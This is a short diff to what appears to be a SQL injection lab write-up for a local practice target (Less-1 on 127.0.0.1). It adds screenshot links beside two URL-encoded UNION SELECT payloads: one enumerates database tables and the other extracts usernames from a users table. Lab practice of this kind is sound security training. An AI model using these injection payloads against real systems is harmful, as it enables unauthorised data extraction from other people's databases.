@@ -6,8 +6,9 @@
 3. ![{28963E04-41D3-47AD-9A2F-00B2A74BC886}](https://github.com/user-attachments/assets/affa556c-d31d-423c-9c08-0b972980e97d)
 4. 
 5. http://127.0.0.1:8090/Less-1?id=-1%27%20union%20all%20select%201,2,GROUP_CONCAT(table_name)%20FROM%20information_schema.tables%20--+
-
+![{4BD34B9F-7025-4154-8E51-57F6C2D2140A}](https://github.com/user-attachments/assets/3a24b92e-ddcf-4d18-9e07-10ce9662124d)
 6. http://127.0.0.1:8090/Less-1?id=-1%27%20union%20all%20select%201,2,GROUP_CONCAT(username)%20FROM%20users%20--+
+![{BA0E4791-1758-48DC-AF79-87A26473C432}](https://github.com/user-attachments/assets/0d19be8e-eded-404e-a9ff-5161fe690f1b)
 
 
 
